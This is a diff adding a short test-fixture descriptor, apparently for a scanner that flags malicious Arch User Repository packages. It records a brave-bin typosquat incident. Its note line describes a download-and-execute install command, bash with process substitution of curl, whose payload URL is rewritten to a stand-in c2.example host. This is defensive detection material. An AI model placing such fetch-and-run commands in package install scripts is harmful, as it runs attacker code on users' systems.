@@ -1,0 +1,6 @@
+min_tier=malicious
+required=IS-SA-SUBST-DOWNLOAD-EXEC,IS-P-INSTALL-TOPLEVEL-CODE
+incident=hellscripter typosquats (brave-bin)
+date=2026-10-07
+source=docs/research/aur-incidents-2026.md
+note=real revision b67b1147d2 of the deleted AUR package 'brave--bin' from the archlinux/aur mirror: a brave-bin typosquat whose .install runs bash <(curl web.archive.org/...gitflic.ru/hellscripter...) at top level; one of 400 such packages. The payload URL is rewritten to c2.example.
